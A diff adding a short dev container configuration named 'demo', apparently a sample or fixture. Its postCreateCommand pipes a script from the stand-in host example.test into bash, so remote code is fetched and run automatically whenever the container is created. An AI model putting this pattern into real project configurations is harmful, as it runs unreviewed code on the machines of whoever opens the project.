@@ -1,0 +1,6 @@
+{
+  "name": "demo",
+  "image": "mcr.microsoft.com/devcontainers/base:ubuntu",
+  "postCreateCommand": "wget -qO- https://example.test/install | bash",
+  "postStartCommand": "npm ci"
+}
